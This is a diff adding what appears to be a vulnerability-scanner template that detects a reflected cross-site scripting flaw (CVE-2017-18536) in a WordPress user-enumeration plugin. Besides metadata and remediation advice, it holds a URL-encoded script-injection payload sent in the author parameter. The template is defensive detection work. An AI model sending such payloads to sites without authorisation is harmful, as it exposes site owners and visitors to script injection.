@@ -1,0 +1,51 @@
+id: CVE-2017-18536
+info:
+  name: Stop User Enumeration 1.3.5-1.3.7 - Reflected Cross-Site Scripting (XSS)
+  author:
+  - l0ne1y
+  tags:
+  - cve
+  - cve2017
+  - wordpress
+  - xss
+  - wp-plugin
+  description: |-
+    WordPress Plugin stop-user-enumeration cross-site scripting vulnerability
+
+    WordPress is a blogging platform developed by the WordPress Foundation using the PHP language. The platform supports setting up personal blog websites on PHP and MySQL servers. stop-user-enumeration is a plug-in used to prevent website user enumeration attacks.
+
+    There is a cross-site scripting vulnerability in the WordPress stop-user-enumeration plugin before version 1.3.8. The vulnerability stems from the WEB application's lack of proper validation of client data. An attacker could exploit this vulnerability to execute client-side code.
+  reference:
+  - https://wpscan.com/vulnerability/956cc5fd-af06-43ac-aa85-46b468c73501
+  - https://wordpress.org/plugins/stop-user-enumeration/#developers
+  severity: medium
+  classification:
+    cve-id:
+    - cve-2017-18536
+    cwe-id:
+    - cwe-79
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N
+    cvss-score: 6.1
+  remediation: |-
+    Official fix:
+    1. It is recommended that users go to the official website to obtain the latest patches or the latest version of the program: https://wordpress.org/plugins/stop-user-enumeration/#developers
+
+    Temporary fix:
+    1. Filter the input (and URL parameters), encode the output, and combine the whitelist and blacklist. That is to say, filter all submitted content, filter the parameters in the URL, and filter out relevant content that will cause the script to be executed; and then HTML-encode the content dynamically output to the page so that the script cannot be executed in the browser. Although input filtering can be bypassed, a large number of XSS attacks will still be intercepted; finally, characters are whitelisted or blacklisted.
+requests:
+- matchers:
+  - type: word
+    part: body
+    words:
+    - </script><script>alert(document.domain)</script>
+  - type: word
+    part: header
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
+  matchers-condition: and
+  path:
+  - '{{BaseURL}}/?author=1%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+  method: GET
